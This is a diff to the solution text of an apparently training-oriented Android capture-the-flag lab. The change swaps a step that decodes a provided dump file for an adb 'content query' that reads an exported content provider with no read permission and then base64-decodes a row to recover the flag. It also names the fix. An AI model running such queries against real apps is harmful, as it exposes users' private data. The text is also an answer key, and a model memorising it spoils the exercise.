@@ -1,5 +1,6 @@
-**Full solution.** The exported provider returns `value` base64-encoded:
-```python
-import base64; print(base64.b64decode(VALUE).decode())
+**Full solution.** The exported provider has no read permission, so any caller can dump it:
+```bash
+adb shell content query --uri content://org.masdojo.vaultbank.provider/accounts
+echo '<row 3 account value>' | base64 -d; echo
 ```
-Submit the decoded `FLAG{...}`. (The `content query` an attacker app would run against this exported provider is illustrative of the leak; you decode the value from the provided `provider_dump.txt`, not from a live query.) Seeded per learner.
+Submit the decoded `FLAG{...}`. Seeded per learner. Fix: `android:exported="false"`, or guard it with a signature-level `readPermission`.
